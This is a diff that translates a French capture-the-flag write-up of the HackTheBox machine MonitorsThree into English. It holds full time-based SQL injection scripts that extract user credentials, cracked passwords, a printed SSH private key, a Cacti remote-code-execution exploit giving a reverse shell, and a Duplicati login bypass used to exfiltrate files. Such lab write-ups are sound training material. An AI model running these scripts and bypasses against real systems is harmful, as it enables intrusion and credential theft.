@@ -39,21 +39,21 @@ layout:
 
 ## Reconnaissance: <a href="#reconnaissance" id="reconnaissance"></a>
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2306).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2307).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.30 -oG allPorts
@@ -61,15 +61,15 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.11.30 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2308).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard.
+Use the extractPorts function to display open ports in a concise format and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (2309).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p80,22 10.10.11.30 -oN targeted
@@ -77,15 +77,15 @@ nmap -sCV -p80,22 10.10.11.30 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2310).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file
 
 <figure><img src="../../../.gitbook/assets/image (2311).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (2312).png" alt=""><figcaption></figcaption></figure>
 
-### Énumération des répertoires:
+### List of directories:
 
-**Recherche uniquement des** répertoires
+**Search only** directories
 
 ```bash
 gobuster dir -u http://monitorsthree.htb -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 200
@@ -93,21 +93,21 @@ gobuster dir -u http://monitorsthree.htb -w /usr/share/SecLists/Discovery/Web-Co
 
 <figure><img src="../../../.gitbook/assets/image (1332).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de fichiers avec extensions spécifiques (PHP, HTML, TXT) dans le répertoire admin :**
+** Search for files with specific extensions (PHP, HTML, TXT) in the admin directory:**
 
 ```bash
 gobuster dir -u http://monitorsthree.htb/admin/ -w /usr/share/SecLists/Discovery/Web-Content/quickhits.txt -t 50 -b '' -x html,php,txt -s 200
 ```
 
-Nous trouvons le fichier `db.php`, mais il ne contient aucune donnée.
+We find the `db.php` file, but it does not contain any data.
 
 <figure><img src="../../../.gitbook/assets/image (1333).png" alt=""><figcaption></figcaption></figure>
 
 ## Injection SQL
 
-#### Détection de la vulnérabilité
+#### Detection of vulnerability
 
-Nous avons identifié une vulnérabilité SQL dans la fonctionnalité "Mot de passe oublié". La payload suivante a été utilisée pour confirmer la vulnérabilité :
+We identified an SQL vulnerability in the "Forgot Password" feature. The following payload was used to confirm the vulnerability:
 
 ```sql
 admin' or 1=1-- -
@@ -115,15 +115,15 @@ admin' or 1=1-- -
 
 <figure><img src="../../../.gitbook/assets/image (1163).png" alt=""><figcaption></figcaption></figure>
 
-#### Confirmation de la vulnérabilité avec une attaque basée sur le temps
+#### Confirmation of vulnerability with time-based attack
 
-Pour confirmer la vulnérabilité, nous avons utilisé une attaque SQL basée sur le temps :
+To confirm the vulnerability, we used a time-based SQL attack:
 
 ```sql
 admin' and sleep(5)-- -
 ```
 
-La réponse a pris 5 secondes, confirmant ainsi la vulnérabilité.
+The response took 5 seconds, thus confirming the vulnerability.
 
 <figure><img src="../../../.gitbook/assets/image (2772).png" alt=""><figcaption></figcaption></figure>
 
@@ -131,11 +131,11 @@ La réponse a pris 5 secondes, confirmant ainsi la vulnérabilité.
 
 #### Automatisation de l'exploitation avec un script Python
 
-Nous avons développé un script Python pour automatiser l'extraction des données via l'injection SQL. Le script a permis d'extraire le nom de la base de données, les noms des tables, des colonnes, et finalement les données sensibles comme les noms d'utilisateur et les mots de passe.
+We developed a Python script to automate data extraction via SQL injection. The script extracted the database name, table names, columns, and finally sensitive data such as usernames and passwords.
 
-### Base de données:
+### Database:
 
-**Exemple de script pour extraire le nom de la base de données :**
+**Example of script to extract the database name:**
 
 ```bash
 python3 exploit.py --url http://monitorsthree.htb/forgot_password.php --delay 1
@@ -170,7 +170,7 @@ def sqli(target_url, delay=1):
     logger.info("Starting SQL injection attack...")
     
     for position in range(1, 100):
-        character_found = False  # Indicateur pour vérifier si un caractère a été trouvé
+        character_found = False  # Indicator to check whether a character was found
         
         for character in characters:
             payload = {
@@ -192,10 +192,10 @@ def sqli(target_url, delay=1):
             if elapsed_time >= delay:
                 extracted_data += character
                 logger.info(f"Extracted data so far: {extracted_data}")
-                character_found = True  # Un caractère a été trouvé
+                character_found = True  # A character was found
                 break
         
-        # Si aucun caractère n'a été trouvé pour cette position, on arrête la boucle
+        # If no character was found for this position, stop the loop
         if not character_found:
             logger.info(f"No character found at position {position}. Ending extraction.")
             break
@@ -213,11 +213,11 @@ if __name__ == '__main__':
     sqli(args.url, args.delay)
 ```
 
-* **Nom de la base de données** : `monitorsthree_db`
+* **Database name**: `monitorsthree_db`
 
 <figure><img src="../../../.gitbook/assets/image (2773).png" alt=""><figcaption></figcaption></figure>
 
-### **Bases de données:**
+### **Databases:**
 
 ```python
 import sys
@@ -248,10 +248,10 @@ def extract_data(target_url, delay, query_template, offset):
     logger.info(f"Extracting database name at offset {offset}...")
     
     for position in range(1, 100):
-        character_found = False  # Indicateur pour vérifier si un caractère a été trouvé
+        character_found = False  # Indicator to check whether a character was found
         
         for character in characters:
-            # Formatage de la requête SQL avec toutes les variables nécessaires
+            # Format the SQL request with all required variables
             payload = {
                 'username': query_template.format(offset=offset, position=position, character=character, delay=delay),
                 'password': 'admin'
@@ -271,10 +271,10 @@ def extract_data(target_url, delay, query_template, offset):
             if elapsed_time >= delay:
                 extracted_data += character
                 logger.info(f"Extracted data so far: {extracted_data}")
-                character_found = True  # Un caractère a été trouvé
+                character_found = True  # A character was found
                 break
         
-        # Si aucun caractère n'a été trouvé pour cette position, on arrête la boucle
+        # If no character was found for this position, stop the loop
         if not character_found:
             logger.info(f"No character found at position {position}. Ending extraction.")
             break
@@ -282,7 +282,7 @@ def extract_data(target_url, delay, query_template, offset):
     return extracted_data
 
 def sqli(target_url, delay=1):
-    # Requête pour extraire les noms des bases de données
+    # Request to extract database names
     query_template = (
         "admin' AND IF(SUBSTR((SELECT schema_name FROM information_schema.schemata LIMIT 1 OFFSET {offset}),{position},1)='{character}',SLEEP({delay}),1)-- -"
     )
@@ -349,10 +349,10 @@ def extract_data(target_url, delay, query_template, offset):
     logger.info(f"Extracting table name at offset {offset}...")
     
     for position in range(1, 100):
-        character_found = False  # Indicateur pour vérifier si un caractère a été trouvé
+        character_found = False  # Indicator to check whether a character was found
         
         for character in characters:
-            # Formatage de la requête SQL avec toutes les variables nécessaires
+            # Format the SQL request with all required variables
             payload = {
                 'username': query_template.format(offset=offset, position=position, character=character, delay=delay),
                 'password': 'admin'
@@ -372,10 +372,10 @@ def extract_data(target_url, delay, query_template, offset):
             if elapsed_time >= delay:
                 extracted_data += character
                 logger.info(f"Extracted data so far: {extracted_data}")
-                character_found = True  # Un caractère a été trouvé
+                character_found = True  # A character was found
                 break
         
-        # Si aucun caractère n'a été trouvé pour cette position, on arrête la boucle
+        # If no character was found for this position, stop the loop
         if not character_found:
             logger.info(f"No character found at position {position}. Ending extraction.")
             break
@@ -383,7 +383,7 @@ def extract_data(target_url, delay, query_template, offset):
     return extracted_data
 
 def sqli(target_url, delay=0.85):
-    # Requête pour extraire les noms des tables de la base de données `monitorsthree_db`
+    # Request to extract table names from the `monitorsthree_db` database
     query_template = (
         "admin' AND IF(SUBSTR((SELECT table_name FROM information_schema.tables WHERE table_schema='monitorsthree_db' LIMIT 1 OFFSET {offset}),{position},1)='{character}',SLEEP({delay}),1)-- -"
     )
@@ -450,10 +450,10 @@ def extract_data(target_url, delay, query_template, offset):
     logger.info(f"Extracting column name at offset {offset}...")
     
     for position in range(1, 100):
-        character_found = False  # Indicateur pour vérifier si un caractère a été trouvé
+        character_found = False  # Indicator to check whether a character was found
         
         for character in characters:
-            # Formatage de la requête SQL avec toutes les variables nécessaires
+            # Format the SQL request with all required variables
             payload = {
                 'username': query_template.format(offset=offset, position=position, character=character, delay=delay),
                 'password': 'admin'
@@ -473,10 +473,10 @@ def extract_data(target_url, delay, query_template, offset):
             if elapsed_time >= delay:
                 extracted_data += character
                 logger.info(f"Extracted data so far: {extracted_data}")
-                character_found = True  # Un caractère a été trouvé
+                character_found = True  # A character was found
                 break
         
-        # Si aucun caractère n'a été trouvé pour cette position, on arrête la boucle
+        # If no character was found for this position, stop the loop
         if not character_found:
             logger.info(f"No character found at position {position}. Ending extraction.")
             break
@@ -484,7 +484,7 @@ def extract_data(target_url, delay, query_template, offset):
     return extracted_data
 
 def sqli(target_url, delay=0.85):
-    # Requête pour extraire les noms des colonnes de la table `users`
+    # Request to extract column names from the `users` table
     query_template = (
         "admin' AND IF(SUBSTR((SELECT column_name FROM information_schema.columns WHERE table_schema='monitorsthree_db' AND table_name='users' LIMIT 1 OFFSET {offset}),{position},1)='{character}',SLEEP({delay}),1)-- -"
     )
@@ -520,7 +520,7 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/image (2776).png" alt=""><figcaption></figcaption></figure>
 
-### **Données extraites** :
+### **Data extracted**:
 
 ```python
 import sys
@@ -551,10 +551,10 @@ def extract_data(target_url, delay, query_template, offset):
     logger.info(f"Extracting data at offset {offset}...")
     
     for position in range(1, 100):
-        character_found = False  # Indicateur pour vérifier si un caractère a été trouvé
+        character_found = False  # Indicator to check whether a character was found
         
         for character in characters:
-            # Formatage de la requête SQL avec toutes les variables nécessaires
+            # Format the SQL request with all required variables
             payload = {
                 'username': query_template.format(offset=offset, position=position, character=character, delay=delay),
                 'password': 'admin'
@@ -574,10 +574,10 @@ def extract_data(target_url, delay, query_template, offset):
             if elapsed_time >= delay:
                 extracted_data += character
                 logger.info(f"Extracted data so far: {extracted_data}")
-                character_found = True  # Un caractère a été trouvé
+                character_found = True  # A character was found
                 break
         
-        # Si aucun caractère n'a été trouvé pour cette position, on arrête la boucle
+        # If no character was found for this position, stop the loop
         if not character_found:
             logger.info(f"No character found at position {position}. Ending extraction.")
             break
@@ -585,12 +585,12 @@ def extract_data(target_url, delay, query_template, offset):
     return extracted_data
 
 def extract_credentials(target_url, delay=0.85):
-    # Requête pour extraire les usernames
+    # Request to extract usernames
     username_query_template = (
         "admin' AND IF(SUBSTR((SELECT username FROM users LIMIT 1 OFFSET {offset}),{position},1)='{character}',SLEEP({delay}),1)-- -"
     )
     
-    # Requête pour extraire les passwords
+    # Request to extract passwords
     password_query_template = (
         "admin' AND IF(SUBSTR((SELECT password FROM users LIMIT 1 OFFSET {offset}),{position},1)='{character}',SLEEP({delay}),1)-- -"
     )
@@ -634,36 +634,36 @@ if __name__ == '__main__':
 
 {% embed url="https://crackstation.net/" %}
 
-Nous avons utilisé **CrackStation** pour cracker les mots de passe hashés. Les identifiants suivants ont été obtenus :
+We used **CrackStation** to crack hash passwords. The following credentials were obtained:
 
 <figure><img src="../../../.gitbook/assets/image (2778).png" alt=""><figcaption></figcaption></figure>
 
-**Identifiants :**
+**Identifiers:**
 
 * Utilisateur : `admin`
-* Mot de passe : `greencacti2001`
+* Password: `greencacti2001`
 
 <figure><img src="../../../.gitbook/assets/{99A84365-CAC2-4F99-B4C2-9ABCD5058FC7}.png" alt=""><figcaption></figcaption></figure>
 
-### **Énumération des sous-domaines:**
+### ** List of sub-domains:**
 
-En utilisant la commande Gobuster pour l'énumération des sous-domaines :
+Using the Gobuster command to enumerate subdomains:
 
 ```bash
 gobuster vhost -u http://monitorsthree.htb --append-domain -w /usr/share/SecLists/Discovery/DNS/subdomains-top1million-5000.txt
 ```
 
-Nous trouvons le sous-domaine `cacti.monitorsthree.htb`.
+We find the `cacti.monitorsthree.htb` subdomain.
 
 <figure><img src="../../../.gitbook/assets/image (1334).png" alt=""><figcaption></figcaption></figure>
 
-Nous ajoutons cette entrée dans `/etc/hosts`.
+We add this entry in `/etc/hosts`.
 
 <figure><img src="../../../.gitbook/assets/image (1336).png" alt=""><figcaption></figcaption></figure>
 
-**Accès au panneau de connexion Cacti :**
+**Access to the Cacti connection panel:**
 
-Le panneau de connexion de Cacti, version 1.2.26, est accessible sur ce sous-domaine. Avec les identifiants `admin:greencacti2001`, nous réussissons à nous connecter.
+The Cacti connection panel, version 1.2.26, is available on this subdomain. With `admin:greencacti2001` credentials, we manage to connect.
 
 <figure><img src="../../../.gitbook/assets/image (1164).png" alt=""><figcaption></figcaption></figure>
 
@@ -671,11 +671,11 @@ Le panneau de connexion de Cacti, version 1.2.26, est accessible sur ce sous-dom
 
 {% embed url="https://github.com/5ma1l/CVE-2024-25641" %}
 
-Pour exploiter la vulnérabilité RCE de Cacti, nous allons modifier un fichier PHP et exécuter un script d'exploitation :
+To exploit Cacti's NCE vulnerability, we will modify a PHP file and run an operating script:
 
 <figure><img src="../../../.gitbook/assets/image (1168).png" alt=""><figcaption></figcaption></figure>
 
-Ce script crée un fichier compressé contenant un payload PHP qui sera injecté sur le serveur cible, nous permettant ainsi d'obtenir une reverse shell.
+This script creates a compressed file containing a PHP payload that will be injected into the target server, allowing us to get a shell reverse.
 
 {% code overflow="wrap" fullWidth="false" %}
 ```bash
@@ -687,7 +687,7 @@ python3 exploit.py http://cacti.monitorsthree.htb/cacti/ admin greencacti2001 -p
 
 ## **Privilege Escalation :**
 
-En explorant le répertoire web `/var/www/html`, nous trouvons des fichiers de base de données dans le dossier `cacti`, notamment le fichier de configuration `config.php` situé dans `/var/www/html/cacti/include/config.php`.
+By exploring the `/var/www/html` web directory, we find database files in the `cacti` folder, including the `config.php` configuration file located in `/var/www/html/cacti/include/config.php`.
 
 Extraits de `config.php` :
 
@@ -699,7 +699,7 @@ $database_port = '3306';
 
 <figure><img src="../../../.gitbook/assets/image (1175).png" alt=""><figcaption></figcaption></figure>
 
-Nous listons ensuite les utilisateurs dans la table `user_auth` de la base de données `cacti` :
+We then list users in the `user_auth` table in the `cacti` database:
 
 <figure><img src="../../../.gitbook/assets/{141E5C94-E5A4-40AE-94DE-72A480601B50}.png" alt=""><figcaption></figcaption></figure>
 
@@ -709,13 +709,13 @@ Select * from user_auth
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1176).png" alt=""><figcaption></figcaption></figure></div>
 
-Nous utilisons `john` pour cracker les mots de passe récupérés :
+We use `john` to crack recovered passwords:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-Cela nous révèle le mot de passe de l'utilisateur `marcus` : `12345678910`.
+This reveals the `marcus` user password: `12345678910`.
 
 <figure><img src="../../../.gitbook/assets/image (1177).png" alt=""><figcaption></figcaption></figure>
 
@@ -723,7 +723,7 @@ Cela nous révèle le mot de passe de l'utilisateur `marcus` : `12345678910`.
 
 <figure><img src="../../../.gitbook/assets/image (1178).png" alt=""><figcaption></figcaption></figure>
 
-Après cette étape, nous obtenons également la clé SSH de l'utilisateur `marcus` :
+After this step, we also get the `marcus` user SSH key:
 
 <figure><img src="../../../.gitbook/assets/image (1159).png" alt=""><figcaption></figcaption></figure>
 
@@ -768,7 +768,7 @@ PA4EYA8sgHR2kAAAAUbWFyY3VzQG1vbml0b3JzdGhyZWUBAgMEBQYH
 -----END OPENSSH PRIVATE KEY-----
 ```
 
-Nous allons d'abord observer les ports ouverts en interne avec la commande suivante :
+We will first observe the ports opened internally with the following command:
 
 ```bash
 netstat -nltp
@@ -776,7 +776,7 @@ netstat -nltp
 
 <figure><img src="../../../.gitbook/assets/image (1153).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Nous allons rediriger le port interne **8200** du serveur vers notre machine locale pour y accéder via notre navigateur. Cette redirection peut être réalisée via SSH avec la commande suivante:
+We will redirect the internal port **8200** from the server to our local machine to access it via our browser. This redirection can be done via SSH with the following command:
 
 ```bash
 ssh -i id_rsa -L 8200:127.0.0.1:8200 marcus@10.10.11.30 -N
@@ -788,21 +788,21 @@ ssh -i id_rsa -L 8200:127.0.0.1:8200 marcus@10.10.11.30 -N
 
 {% embed url="https://github.com/duplicati/duplicati/issues/5197" %}
 
-Lors de l'analyse de la machine cible, un portail web **Duplicati** a été découvert. Ce portail présentait un panneau d'authentification demandant un mot de passe.
+During the analysis of the target machine, a **Duplicati** web portal was discovered. This portal had an authentication panel asking for a password.
 
 <figure><img src="../../../.gitbook/assets/image (1154).png" alt=""><figcaption></figcaption></figure>
 
 {% hint style="info" %}
-Duplicati est un client de sauvegarde qui stocke de manière sécurisée des sauvegardes à distance encryptées, incrémentielles et compressées de fichiers locaux sur des services de stockage en nuage et des serveurs de fichiers
+Duplicati is a backup client that securely stores encrypted, incremental and compressed remote backups of local files on cloud storage services and file servers
 {% endhint %}
 
-En explorant le système, le répertoire de configuration de Duplicati a été localisé dans `/opt/duplicati`. Un fichier SQLite nommé `Duplicati-server.sqlite` a été identifié comme potentiellement contenant des informations sensibles.
+By exploring the system, the Duplicati configuration directory was located in `/opt/duplicati`. A SQLite file called `Duplicati-server.sqlite` has been identified as potentially containing sensitive information.
 
 <figure><img src="../../../.gitbook/assets/image (2780).png" alt=""><figcaption></figcaption></figure>
 
-#### Téléchargement du fichier SQLite
+#### Download SQLite file
 
-Pour analyser ce fichier, il a été téléchargé sur notre machine locale en utilisant un serveur HTTP Python :
+To analyze this file, it was downloaded to our local machine using a Python HTTP server:
 
 ```bash
 python3 -m http.server 4444
@@ -814,15 +814,15 @@ wget http://10.10.11.30:4444/Duplicati-server.sqlite
 
 <figure><img src="../../../.gitbook/assets/image (2781).png" alt=""><figcaption></figcaption></figure>
 
-#### Analyse du fichier SQLite
+#### Analysis of SQLite file
 
-Le fichier a été ouvert avec l'outil `sqlite3` pour examiner son contenu :
+The file was opened with the `sqlite3` tool to review its content:
 
 ```bash
 sqlite3 Duplicati-server.sqlite
 ```
 
-Les tables ont été listées, et la table `option` a été sélectionnée pour extraction des données :
+The tables were listed, and the `option` table was selected for data extraction:
 
 ```sql
 .tables
@@ -831,16 +831,16 @@ select * from option;
 
 <figure><img src="../../../.gitbook/assets/image (2782).png" alt=""><figcaption></figcaption></figure>
 
-| Clé                               | Valeur                                         |
+| Key                               | Value                                          |
 | --------------------------------- | ---------------------------------------------- |
 | `server-passphrase`               | `Wb6e855L3sN9LTaCuwPXuautswTIQbekmMAr7BrK2Ho=` |
 | `server-passphrase-salt`          | `xTfykWV1dATpFZvPhClEJLJzYA5A4L74hX7FK8XmY0I=` |
 | `server-passphrase-trayicon`      | `ce13157b-a06e-4b60-811d-60d294e8d0ae`         |
 | `server-passphrase-trayicon-hash` | `L6FxIB9fOxk9uueTx270v9+1OQIJFfV7GfyN3pA83WE=` |
 
-#### Conversion de la passphrase
+#### Passphrase Conversion
 
-La valeur de `server-passphrase` est encodée en Base64. Pour la décoder et la convertir en format hexadécimal, on utilise la commande suivante :
+The value of `server-passphrase` is encoded in Base64. To decode and convert it into hexadecimal format, the following command is used:
 
 ```bash
 echo "Wb6e855L3sN9LTaCuwPXuautswTIQbekmMAr7BrK2Ho=" | base64 -d | xxd -p -c 256
@@ -848,29 +848,29 @@ echo "Wb6e855L3sN9LTaCuwPXuautswTIQbekmMAr7BrK2Ho=" | base64 -d | xxd -p -c 256
 
 <figure><img src="../../../.gitbook/assets/image (2783).png" alt=""><figcaption></figcaption></figure>
 
-#### Cela a donné la valeur hexadécimale suivante :
+#### This gave the following hexadecimal value:
 
 ```excel-formula
 59be9ef39e4bdec37d2d3682bb03d7b9abadb304c841b7a498c02bec1acad87a
 ```
 
-### Calcul du mot de passe final
+### Calculation of the final password
 
-Pour générer le mot de passe final, les étapes suivantes ont été exécutées dans la console du navigateur :
+To generate the final password, the following steps were performed in the browser console:
 
-**Définition de la passphrase salée** :
+**Definition of salted passphrase**:
 
 ```javascript
 var saltedpwd = '59be9ef39e4bdec37d2d3682bb03d7b9abadb304c841b7a498c02bec1acad87a';
 ```
 
-### Interception de la requête avec BurpSuite
+### Interception of the request with Burp Suite
 
-Nous interceptons la requête et l'envoyons sur do intercept -> response to this request et ensuite nous cliquons sur forward.
+We intercept the request and send it to do intercept -> answer to this request and then click forward.
 
 <figure><img src="../../../.gitbook/assets/{D32B0164-BE76-43A0-886A-887493EBC35D}.png" alt=""><figcaption></figcaption></figure>
 
-Une requête HTTP a été interceptée avec **Burp Suite** révélant les informations suivantes:
+An HTTP query was intercepted with **Burp Suite** revealing the following information:
 
 <figure><img src="../../../.gitbook/assets/{1DC9B5E1-4BE2-43F3-85F3-81AB8284C7CC}.png" alt=""><figcaption></figcaption></figure>
 
@@ -882,9 +882,9 @@ Une requête HTTP a été interceptée avec **Burp Suite** révélant les inform
 }
 ```
 
-Le champ `Salt` correspond à la valeur `server-passphrase-salt` extraite de la base de données
+The field `Salt` corresponds to the value `server-passphrase-salt` extracted from the database
 
-**Calcul du mot de passe noncé** :
+**Nonce Password Calculation:**
 
 {% code overflow="wrap" %}
 ```javascript
@@ -892,7 +892,7 @@ var noncedpwd = CryptoJS.SHA256(CryptoJS.enc.Hex.parse(CryptoJS.enc.Base64.parse
 ```
 {% endcode %}
 
-**Affichage du résultat** :
+**Display of result**:
 
 ```javascript
 console.log(noncedpwd);
@@ -900,36 +900,36 @@ console.log(noncedpwd);
 
 <figure><img src="../../../.gitbook/assets/{1FC41904-8825-46A9-9E12-790CD32A19EE}.png" alt=""><figcaption></figcaption></figure>
 
-Le mot de passe généré (`noncedpwd`) est :
+The generated password (`noncedpwd`) is:
 
 `bx8guiLaAag+uz6Ud+HRnu9mAb/kmzQB37Ht6e8WisA=`
 
-#### Injection du mot de passe et exploitation
+#### Password Injection and Operation
 
-1. Copier-coller le mot de passe calculé.
+1. Copy and paste the calculated password.
 2. Utiliser **Ctrl + U** pour l’encoder en **URL**.
 
 <figure><img src="../../../.gitbook/assets/{76B808E8-6390-4783-BB98-7BDC96D14014}.png" alt=""><figcaption></figcaption></figure>
 
-3. Cliquer à nouveau sur **Forward** pour finaliser l’exploitation.
+3. Click **Forward** again to complete the operation.
 
 ### Duplicati Backup Reading Files
 
 <figure><img src="../../../.gitbook/assets/{C96AF78B-42D3-40F0-9D12-AFBFE252A742}.png" alt=""><figcaption></figcaption></figure>
 
-Maintenant que nous avons accès au **panneau d'administration de Duplicati**, nous allons créer une nouvelle sauvegarde avec pour objectif d'exfiltrer la **clé SSH**.
+Now that we have access to the **Duplicati administration panel**, we will create a new backup with the goal of exfiling the **SSH** key.
 
 <figure><img src="../../../.gitbook/assets/{C581B276-030B-4F73-8D7F-FD97292E159D}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse de la configuration Docker**\
-En observant le fichier `docker-compose.yml`, nous constatons que les fichiers sont stockés sur le répertoire **source** du système hôte, monté dans le conteneur.
+**Analysis of the Docker configuration**\
+By observing the `docker-compose.yml` file, we find that the files are stored on the **source** directory of the host system, mounted in the container.
 
 <figure><img src="../../../.gitbook/assets/{107BE729-A34A-4F6E-B0DB-91C479FB46A3}.png" alt="" width="541"><figcaption></figcaption></figure>
 
-**Sélection du répertoire cible**\
-Pour garantir l'accès aux fichiers sensibles, nous définissons la destination du **backup** sur ce répertoire en sélectionnant:
+**Selection of target directory**\
+To ensure access to sensitive files, we set the destination of the **backup** on this directory by selecting:
 
-* **Dossier source** : `/source/home/marcus/`
+* **Source file**: `/source/home/marcus/`
 
 <figure><img src="../../../.gitbook/assets/{05793313-D41C-4DBC-A0CA-DEC0A07890FE}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -937,25 +937,25 @@ Pour garantir l'accès aux fichiers sensibles, nous définissons la destination 
 
 <figure><img src="../../../.gitbook/assets/{2D9AB280-A31A-4777-B3E3-FA09A52CFC4B}.png" alt=""><figcaption></figcaption></figure>
 
-**Finalisation de la configuration**
+**Finalization of the configuration**
 
-* Enregistrer la configuration.
+* Save configuration.
 
 <figure><img src="../../../.gitbook/assets/{A0AEFD64-7E82-4546-A016-7CC67F8E0BF5}.png" alt=""><figcaption></figcaption></figure>
 
-* Lancer la **sauvegarde** pour récupérer les fichiers ciblés.
+* Run **Save** to recover targeted files.
 
 <figure><img src="../../../.gitbook/assets/image (768).png" alt=""><figcaption></figcaption></figure>
 
-### Extraction des fichiers sauvegardés
+### Extracting Saved Files
 
-Après l'exécution de la **copie de sécurité**, trois archives ZIP sont générées.
+After execution of the **security copy**, three ZIP archives are generated.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/{3FC97933-3DD0-4039-BDE0-6B62873924D3}.png" alt=""><figcaption></figcaption></figure></div>
 
-* **Accès aux fichiers**
-  * Une tentative d’ouverture directe des fichiers échoue en raison de restrictions d’accès.
-  * Cependant, via **Duplicati**, nous utilisons l’option **Restore Files** pour récupérer le contenu.
+* **Access to files**
+  * An attempt to open files directly fails due to access restrictions.
+  * However, via **Duplicati**, we use **Restore Files** option to recover content.
 
 <figure><img src="../../../.gitbook/assets/{02FC31AE-3131-47E1-9403-9CCBB58EA1FF}.png" alt=""><figcaption></figcaption></figure>
 
@@ -965,7 +965,7 @@ Après l'exécution de la **copie de sécurité**, trois archives ZIP sont gén�
 
 <figure><img src="../../../.gitbook/assets/{CD5A6CE4-10C7-4C87-AA56-90B2B3119F1F}.png" alt=""><figcaption></figcaption></figure>
 
-Sélection du dossier **`/source/home/marcus/`** comme source de restauration.
+Selection of folder **`/source/home/marcus/`** as a source of restoration.
 
 <figure><img src="../../../.gitbook/assets/{AE27CF6D-8AC7-4CF2-BE09-04E27D1C2E4F}.png" alt=""><figcaption></figcaption></figure>
 
@@ -973,7 +973,7 @@ Sélection du dossier **`/source/home/marcus/`** comme source de restauration.
 
 ### Flag root.txt :)
 
-Après la restauration, nous explorons les fichiers et découvrons **`root.txt`** ! 🎉
+After restoration, we explore the files and discover **`root.txt`**! 
 
 <figure><img src="../../../.gitbook/assets/{BB28CC4D-9D4B-43E6-B897-344EE8FD4633}.png" alt=""><figcaption></figcaption></figure>
 
